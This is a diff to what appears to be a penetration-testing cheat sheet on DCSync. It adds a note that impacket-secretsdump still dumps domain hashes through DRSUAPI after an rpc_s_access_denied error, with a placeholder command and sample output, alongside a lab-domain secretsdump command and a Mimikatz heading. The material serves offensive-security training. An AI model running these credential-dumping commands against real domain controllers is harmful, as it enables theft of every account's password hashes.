@@ -40,6 +40,19 @@ impacket-secretsdump -just-dc-user administrator INLANEFREIGHT/adunn@172.16.5.5
 # -user-status     Show if user is disabled
 ```
 
+An observed `secretsdump` run with a replication-privileged account still retrieved domain hashes after its initial RemoteOperations step returned `rpc_s_access_denied`. The DRSUAPI step is the evidence that DCSync succeeded:
+
+```bash
+impacket-secretsdump DOMAIN/REPLICATION_USER:'PASSWORD'@DC_IP
+```
+
+```text
+[-] RemoteOperations failed: DCERPC Runtime Error: code: 0x5 - rpc_s_access_denied
+[*] Dumping Domain Credentials (domain\uid:rid:lmhash:nthash)
+[*] Using the DRSUAPI method to get NTDS.DIT secrets
+Administrator:500:LM_HASH:NT_HASH:::
+```
+
 ### From Windows with Mimikatz
 
 ```
